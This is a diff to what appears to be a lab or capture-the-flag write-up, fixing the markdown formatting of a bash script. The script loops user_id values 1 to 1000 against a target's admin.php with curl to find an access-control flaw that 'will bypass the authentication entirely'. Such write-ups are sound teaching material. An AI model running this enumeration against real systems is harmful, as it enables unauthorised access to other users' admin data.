@@ -465,32 +465,27 @@ Will bypass the authentication entirely.
 ### We will use the bash script
 
 We will use the bash script:
+
+```bash
 #!/bin/bash
 
 # Define the base URL and cookie
-BASE_URL="http://`<target-IP>`:`<target-port>`/admin.php"
+BASE_URL="http://<target-IP>:<target-port>/admin.php"
 
-# Iterate through user_id values from 1 to 200
+# Iterate through user_id values from 1 to 1000
 for USER_ID in {1..1000}; do
-# echo "Checking user_id: $USER_ID"
+    # Send the GET request and capture the response
+    RESPONSE=$(curl -s -G "$BASE_URL" \
+        --data-urlencode "user_id=$USER_ID" \
+        -H "Host: <target-IP>:<target-port>")
 
-# Send the GET request and capture the response
-RESPONSE=$(curl -s -G "$BASE_URL" \
---data-urlencode "user_id=$USER_ID" \
--H "Host: `<target-IP>`:`<target-port>`")
-
-# Check if 'admin data' is in the response
-if ! echo "$RESPONSE" | grep -q "admin data"; then
-```bash
-echo "The string 'admin data' was NOT found for
-user_id: $USER_ID"
-exit 0
-```
-fi
-
+    # Check if 'admin data' is in the response
+    if ! echo "$RESPONSE" | grep -q "admin data"; then
+        echo "The string 'admin data' was NOT found for user_id: $USER_ID"
+        exit 0
+    fi
 done
 
-```bash
 echo "Checked all user_id values without finding an issue."
 ```
 
